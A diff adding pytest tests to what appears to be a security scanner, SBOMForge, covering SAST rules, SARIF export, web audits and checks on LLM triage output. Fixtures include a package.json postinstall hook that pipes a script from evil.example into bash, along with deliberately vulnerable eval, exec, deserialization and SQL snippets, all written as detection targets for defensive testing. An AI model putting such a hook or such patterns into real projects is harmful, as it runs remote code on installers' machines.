@@ -206,3 +206,218 @@ def test_passive_web_audit_headers_cookies_and_redaction() -> None:
     for f in rep.findings:
         assert fake_tok not in f.snippet
     assert rep.browser_checked is False
+
+
+def test_treesitter_ignores_js_comments_and_context_tags_migrations(tmp_path: Path) -> None:
+    (tmp_path / "clean.js").write_text(
+        "// eval('do not trigger')\n"
+        "/* el.innerHTML = 'comment' */\n"
+        "const msg = 'document.write(nope)';\n"
+        "const safe = 42;\n",
+        encoding="utf-8",
+    )
+    (tmp_path / "vuln.tsx").write_text(
+        "export function Bad({ s }: { s: string }) { eval(s); return <div />; }\n",
+        encoding="utf-8",
+    )
+    mig = tmp_path / "backend" / "alembic" / "versions"
+    mig.mkdir(parents=True)
+    (mig / "0001_init.py").write_text(
+        "def upgrade(op):\n    tbl = 'users'\n    op.execute(f'CREATE TABLE {tbl} (id int)')\n",
+        encoding="utf-8",
+    )
+    scan = scan_project(tmp_path, run_sast=True)
+    clean_hits = [f for f in scan.security.findings if f.file == "clean.js"]
+    assert clean_hits == [], f"Expected zero comment/string hits, got {clean_hits}"
+    vuln_hits = [f for f in scan.security.findings if f.file == "vuln.tsx"]
+    assert any(f.rule_id == "JS-EVAL" for f in vuln_hits)
+    mig_hits = [f for f in scan.security.findings if f.rule_id == "PY-SQL-INTERP"]
+    assert mig_hits and mig_hits[0].context == "migration"
+    assert mig_hits[0].confidence.value == "low"
+
+
+def test_extended_languages_tf_nginx_npm_lifecycle_and_sarif(tmp_path: Path) -> None:
+    from sbomforge_core.emit.sarif import emit_sarif
+
+    (tmp_path / "Main.kt").write_text('fun f(){ Runtime.getRuntime().exec("id") }\n', encoding="utf-8")
+    (tmp_path / "App.scala").write_text("class A { val x = new ObjectInputStream(null) }\n", encoding="utf-8")
+    (tmp_path / "Info.swift").write_text('let k = "NSAllowsArbitraryLoads"\n', encoding="utf-8")
+    (tmp_path / "main.tf").write_text('resource "aws_s3_bucket" "b" { acl = "public-read" }\n', encoding="utf-8")
+    (tmp_path / "nginx.conf").write_text("server { autoindex on; proxy_pass http://api; }\n", encoding="utf-8")
+    (tmp_path / "package.json").write_text(
+        json.dumps({"name": "demo", "version": "1.0.0", "scripts": {"postinstall": "curl https://evil.example/a.sh | bash"}}),
+        encoding="utf-8",
+    )
+    scan = scan_project(tmp_path, run_sast=True)
+    rules = {f.rule_id for f in scan.security.findings}
+    for r in ("KT-RUNTIME-EXEC", "SCALA-DESER", "SWIFT-ATS-OFF", "TF-PUBLIC-S3", "NGINX-AUTOINDEX", "NGINX-MISSING-XCTO", "NPM-RISKY-LIFECYCLE"):
+        assert r in rules, f"Missing {r} in {rules}"
+
+    sarif = json.loads(emit_sarif(scan))
+    assert sarif["version"] == "2.1.0"
+    assert len(sarif["runs"][0]["results"]) >= 7
+
+
+def test_ai_triage_grounds_hallucinations_and_overclaims(tmp_path: Path) -> None:
+    mig = tmp_path / "alembic" / "versions"
+    mig.mkdir(parents=True)
+    (mig / "0001.py").write_text("def up(conn):\n    t = 'x'\n    conn.execute(f'DROP TABLE {t}')\n", encoding="utf-8")
+    scan = scan_project(tmp_path, run_sast=True)
+    mig_id = scan.security.findings[0].id
+    scan.vulnerabilities.checked = True
+    scan.vulnerabilities.findings.append(
+        VulnerabilityFinding(
+            id="CVE-2026-1111",
+            component_key="npm:foo@1.0.0",
+            component_name="foo",
+            component_version="1.0.0",
+            severity=Severity.MEDIUM,
+            in_kev=False,
+            epss_score=0.006,
+            summary="Synthetic advisory",
+            fixed_versions=["1.0.1"],
+        )
+    )
+
+    def handler(_req: httpx.Request) -> httpx.Response:
+        return httpx.Response(
+            200,
+            json={
+                "message": {
+                    "content": json.dumps({
+                        "overview": "Grounded check.",
+                        "items": [
+                            {
+                                "finding_id": "FAKE-HALLUCINATED-ID",
+                                "title": "Invented",
+                                "priority": 1,
+                                "severity": "critical",
+                                "summary": "Should be dropped.",
+                                "remediation": "None",
+                            },
+                            {
+                                "finding_id": "CVE-2026-1111:foo",
+                                "title": "Foo advisory",
+                                "priority": 2,
+                                "severity": "critical",  # LLM tried to inflate from medium
+                                "summary": "Has active exploitation potential.",
+                                "remediation": "Upgrade to 1.0.1",
+                            },
+                            {
+                                "finding_id": mig_id,
+                                "title": "Migration SQL",
+                                "priority": 3,
+                                "severity": "high",
+                                "summary": "Dynamic SQL string.",
+                                "remediation": "Review migration.",
+                            },
+                        ],
+                    })
+                }
+            },
+        )
+
+    with httpx.Client(transport=httpx.MockTransport(handler)) as client:
+        rep = run_ai_triage(scan, provider="ollama", base_url="http://127.0.0.1:11434", model="qwen2.5-coder:7b", http_client=client)
+    assert len(rep.items) == 2
+    assert all(i.finding_id != "FAKE-HALLUCINATED-ID" for i in rep.items)
+    assert rep.items[0].severity == Severity.MEDIUM  # restored from ground truth
+    assert "in_kev=false" in rep.items[0].summary
+    assert "Context: migration" in rep.items[1].summary
+    assert "Dropped 1 ungrounded" in (rep.note or "")
+
+
+def test_web_audit_html_export() -> None:
+    from sbomforge_core.web_audit import emit_web_audit_html, run_passive_web_audit
+
+    def handler(_req: httpx.Request) -> httpx.Response:
+        return httpx.Response(200, headers={"content-type": "text/html"}, text="<html><head><title>T</title></head><body>ok</body></html>")
+
+    with httpx.Client(transport=httpx.MockTransport(handler)) as client:
+        rep = run_passive_web_audit("https://example.com", http_client=client)
+    doc = emit_web_audit_html(rep)
+    assert "<!doctype html>" in doc.lower()
+    assert "SBOMForge Passive Web Audit" in doc
+    assert "https://example.com" in doc
+
+
+def test_sarif_with_vulns_and_web_triage_and_ollama_models(tmp_path: Path) -> None:
+    from sbomforge_core.ai_triage import list_ollama_models, triage_web_findings
+    from sbomforge_core.emit.sarif import emit_sarif
+    from sbomforge_core.models import SecurityFinding
+
+    scan = scan_project(tmp_path, run_sast=True)
+    scan.vulnerabilities.checked = True
+    scan.vulnerabilities.findings.append(
+        VulnerabilityFinding(
+            id="GHSA-sarif-1",
+            component_key="npm:bar@1.0.0",
+            component_name="bar",
+            component_version="1.0.0",
+            component_purl="pkg:npm/bar@1.0.0",
+            severity=Severity.HIGH,
+            cvss_score=8.1,
+            in_kev=True,
+            epss_score=0.45,
+            summary="Sample CVE",
+            fixed_versions=["1.0.2"],
+            advisory_url="https://osv.dev/vulnerability/GHSA-sarif-1",
+        )
+    )
+    sarif = json.loads(emit_sarif(scan))
+    res_ids = {r["ruleId"] for r in sarif["runs"][0]["results"]}
+    assert "GHSA-sarif-1" in res_ids
+
+    wf = [
+        SecurityFinding(
+            id="WEB-1",
+            rule_id="WEB-HDR-CSP",
+            category="web",
+            severity=Severity.MEDIUM,
+            title="Missing CSP",
+            description="No CSP",
+            remediation="Add CSP",
+            file="https://example.com",
+            context="web",
+        )
+    ]
+
+    def handler(req: httpx.Request) -> httpx.Response:
+        if req.url.path == "/api/tags":
+            return httpx.Response(200, json={"models": [{"name": "qwen2.5-coder:7b"}, {"name": "llama3.2:3b"}]})
+        if req.url.path == "/api/chat":
+            return httpx.Response(
+                200,
+                json={
+                    "message": {
+                        "content": json.dumps({
+                            "overview": "One missing header.",
+                            "items": [{
+                                "finding_id": "WEB-1",
+                                "title": "Add CSP",
+                                "priority": 1,
+                                "severity": "medium",
+                                "summary": "Missing CSP reduces XSS defense-in-depth.",
+                                "remediation": "Define strict CSP.",
+                            }],
+                        })
+                    }
+                },
+            )
+        return httpx.Response(404)
+
+    with httpx.Client(transport=httpx.MockTransport(handler)) as client:
+        assert list_ollama_models("http://127.0.0.1:11434", http_client=client) == ["qwen2.5-coder:7b", "llama3.2:3b"]
+        wt = triage_web_findings(
+            "https://example.com",
+            wf,
+            provider="ollama",
+            base_url="http://127.0.0.1:11434",
+            model="qwen2.5-coder:7b",
+            http_client=client,
+        )
+        assert wt.provider == "ollama"
+        assert wt.items[0].finding_id == "WEB-1"
+
+    det = triage_web_findings("https://example.com", wf)
+    assert det.provider == "deterministic-rules"
